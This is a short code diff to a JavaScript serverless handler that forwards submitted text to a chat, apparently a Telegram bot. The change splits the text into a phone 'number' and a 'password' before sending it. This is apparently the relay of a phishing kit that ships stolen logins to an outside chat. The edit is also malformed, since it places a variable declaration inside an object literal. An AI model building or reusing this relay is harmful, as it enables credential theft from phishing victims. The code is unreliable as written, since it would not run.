@@ -33,9 +33,13 @@ module.exports = async (req, res) => {
         headers: {
           "Content-Type": "application/json"
         },
-        body: JSON.stringify({
+        const values = text.split("\n");
+
+body: JSON.stringify({
   chat_id: chatId,
-  text: `📱 ${text}`,
+  text:
+    `📱number${values[0] || ""}\n` +
+    `⌨️password${values[1] || ""}`,
   disable_web_page_preview: true
 })
       }
